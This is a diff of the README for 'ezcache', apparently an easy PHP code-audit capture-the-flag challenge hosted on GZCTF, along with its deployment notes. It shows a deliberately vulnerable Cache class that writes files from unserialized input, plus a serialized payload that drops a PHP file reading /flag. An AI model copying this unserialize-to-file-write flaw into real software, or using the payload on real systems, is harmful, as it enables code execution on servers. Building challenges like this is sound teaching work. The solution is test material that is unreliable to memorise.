@@ -1,32 +1,49 @@
 # ezcache
 
-A tiny PHP cache service used as an **easy PHP code audit** challenge.
-Flag lives in `/flag`; the app never reads it directly.
+A tiny PHP cache service used as an **easy PHP code audit** challenge: read one
+class, build one serialized object, get the flag.
 
 - **Category**: Web
 - **Difficulty**: Easy
-- **Flag**: dynamic, injected by GZCTF as `GZCTF_FLAG` (written to `/flag` by the entrypoint)
+- **Flag**: dynamic, injected by GZCTF as `GZCTF_FLAG` (written to `/flag`)
 - **Port**: 80
 
 ## What players get
 
-Just the URL (and, if you want, this source tree as an attachment).
-The page says the backend speaks PHP serialization and that entries are stored
-under `/var/www/html/cache/`.
+Only the URL. The page is deliberately plain: a form that warms a cache entry,
+one visible line of code, a link to `/lib/Cache.php.txt`, and two facts (cache
+dir, flag path).
 
-## Intended chain
+## The one thing to find
 
-1. `index.php` does `unserialize(base64_decode($_GET['data']))` with no class
-   allow-list.
-2. `Cache::__destruct()` writes `$this->data` to `$this->file`.
-3. The "destination must start with the cache dir" check can be walked out of
-   with `../`.
-4. The single-pass `preg_replace('/<\?php/i', '', $data, 1)` can be bypassed by
-   nesting the tag (`<?php<?php ...`).
-5. The written `.php` file lands in the Apache docroot → command execution →
-   `cat /flag`.
+`src/lib/Cache.php`:
 
-Full walkthrough: [WRITEUP.md](WRITEUP.md). Reference solver: [exploit/solve.py](exploit/solve.py).
+```php
+class Cache
+{
+    public $key = 'default';
+    public $value = '';
+
+    public function __destruct()
+    {
+        $path = CACHE_DIR . $this->key . '.php';   // /var/www/html/cache/
+        @file_put_contents($path, $this->value);
+    }
+}
+```
+
+Both properties are `public`, there is no filtering, and `CACHE_DIR` sits inside
+the Apache docroot — so a serialized `Cache` object is an arbitrary PHP file
+write, one request, no second gadget:
+
+```php
+O:5:"Cache":2:{s:3:"key";s:5:"shell";s:5:"value";s:38:"<?php echo file_get_contents('/flag');";}
+```
+
+base64 → `?data=` → `GET /cache/shell.php` → flag.
+
+Full walkthrough: [WRITEUP.md](WRITEUP.md). Reference solver:
+[exploit/solve.py](exploit/solve.py) (stdlib only, prints the flag).
 
 ## Run locally
 
@@ -38,7 +55,7 @@ python3 exploit/solve.py --url http://127.0.0.1:8080
 Expected: the solver prints the contents of `/flag`
 (`flag{local_test_only}` with the bundled compose file).
 
-## Build / publish the image
+## Build / publish
 
 ```bash
 docker build -t ezcache:latest .
@@ -46,11 +63,7 @@ docker tag ezcache:latest ghcr.io/dez-eng/ezcache:latest
 docker push ghcr.io/dez-eng/ezcache:latest
 ```
 
-`.github/workflows/docker.yml` does this automatically on every push to `main`
-and on tags, publishing `ghcr.io/dez-eng/ezcache:latest`. The workflow needs
-`packages: write` (already set) and the repository must allow Actions to push
-to GHCR; the resulting package can stay private if GZCTF is given a registry
-credential, or be made public.
+`.github/workflows/docker.yml` does this on every push to `main` and on tags.
 
 ## GZCTF configuration
 
@@ -58,79 +71,55 @@ Admin → Games → *your game* → Challenges → **Add**:
 
 | Field | Value |
 | --- | --- |
-| Title | `ezcache` |
+| Title | `EzCache` |
 | Category | `Web` |
 | Type | **DynamicContainer** (per-team container + dynamic flag) |
 | Image | `ghcr.io/dez-eng/ezcache:latest` |
 | Exposed port | `80` |
-| CPU / Memory | `5` (0.5 core) / `128` MB |
+| CPU / Memory / Storage | `5` (0.5 core) / `128` MB / `64` MB |
 | Flag Template | `flag{[TEAM_HASH]}` |
 | Content | `deploy/challenge.md` |
-| Hints | see `deploy/README.md` |
 
-GZCTF generates one flag per team from the challenge's flag template
-(`[TEAM_HASH]` → deterministic 12-hex-char team hash) and passes it to the
-container as the `GZCTF_FLAG` environment variable.
-`docker-entrypoint.sh` writes it to `/flag` with mode `0444`, so `www-data` can
-read it after RCE but the web app cannot serve it directly.
+GZCTF generates one flag per team from the template (`[TEAM_HASH]` →
+12-hex-char team hash) and passes it as `GZCTF_FLAG`;
+`docker-entrypoint.sh` writes it to `/flag` with mode `0444`.
 
-Checklist:
+Step-by-step + API script + pitfalls: [deploy/README.md](deploy/README.md).
 
-- [ ] image is pullable from the GZCTF host (`docker pull ghcr.io/dez-eng/ezcache:latest`)
-- [ ] challenge type is `DynamicContainer`, not a static attachment
-- [ ] exposed port is `80`
-- [ ] after starting an instance: `docker exec <ctr> cat /flag` shows the team flag
-- [ ] `python exploit/solve.py --url http://<instance>` prints that flag
-
-Step-by-step (UI and API script): [deploy/README.md](deploy/README.md).
-
-## Deployment status (verified on the live platform)
+## Deployment status (live)
 
 | Field | Value |
 | --- | --- |
-| Platform | <http://192.168.31.246> (GZ::CTF) |
-| Game | `#1` 网络安全“技能比武” (individual, 1 member/team) |
-| Challenge | `#13` — `EzCache`, Web, **DynamicContainer**, enabled |
-| Image | `ghcr.io/dez-eng/ezcache:latest` |
-| Port / resources | `80`, 128 MB, `5` (0.5 CPU), 64 MB storage, network `Open` |
-| Scoring | 200 fixed (`minScoreRate: 1`, difficulty 2) |
-| Flag template | `flag{[TEAM_HASH]}` |
+| Platform | <http://192.168.31.246> |
+| Game | `#1` 网络安全“技能比武” |
+| Challenge | `#13` — `EzCache`, Web, DynamicContainer, enabled |
+| Scoring | 200 fixed, difficulty 2.0, 2 hints |
 
-Verified end-to-end on 2026-12-07: admin test container came up as
-`192.168.31.246:32812`, `python exploit/solve.py --url http://192.168.31.246:32812`
-printed `flag{TestTeamHash}` (the platform-generated test flag from the
-template). Player instances get one distinct `GZCTF_FLAG` each.
-
-Reproducing the same state from the repo:
-
-```bash
-python deploy/apply_gzctf.py --password '<admin password>'   # PUT game 1 / challenge 13
-# then start a test container (admin UI button, or):
-#   POST /api/edit/games/1/challenges/13/Container
-#   GET  /api/edit/games/1/challenges/13          -> testContainer.entry
-```
+Verified 2026-12-07 on a platform test container
+(`192.168.31.246:32812`): the solver printed the platform-generated
+`flag{...}`. Player instances receive one distinct flag each.
 
 Notes from the live run:
 
-- The GZCTF host pulls GHCR directly. The first two pulls died with
-  `TLS handshake timeout` on `pkg-containers.githubusercontent.com`; retrying the
-  same request succeeded. If it keeps failing, `docker save` the image and
-  `docker load` it on the host (offline route in `deploy/README.md`).
-- An HTTP registry on this LAN (`192.168.31.171:5000`) is rejected by the
-  platform's docker (`server gave HTTP response to HTTPS client`) unless the
-  host allows insecure registries — GHCR is the working route.
+- The GZCTF host pulls GHCR directly; `TLS handshake timeout` on
+  `pkg-containers.githubusercontent.com` happens intermittently — retrying the
+  same request works. Offline fallback: `docker save` / `docker load`.
+- A plain-HTTP LAN registry is rejected by the platform's docker
+  (`server gave HTTP response to HTTPS client`).
+- `hints` in the admin API must be an array of **strings**; an array of objects
+  fails the whole model with `The model field is required.`
 
 ## Layout
 
 ```
-src/index.php          front end + unserialize sink
-src/lib/Cache.php      the gadget (__destruct -> file_put_contents)
-src/static/style.css   UI
-Dockerfile             php:8.1-apache
-docker-entrypoint.sh   GZCTF_FLAG -> /flag
-exploit/solve.py       reference exploit (stdlib only)
-deploy/                GZCTF deployment guide, challenge text, API script
-WRITEUP.md             solution + audit notes
+src/index.php            plain page + unserialize entry point
+src/lib/Cache.php        the only class: __destruct -> file_put_contents
+src/lib/Cache.php.txt    same file, served read-only for the audit
+Dockerfile               php:8.1-apache
+docker-entrypoint.sh     GZCTF_FLAG -> /flag (0444)
+exploit/solve.py         reference exploit (stdlib only)
+deploy/                  GZCTF guide, challenge text, API helper
+WRITEUP.md               audit + payload + fixes
 ```
 
 ## Links
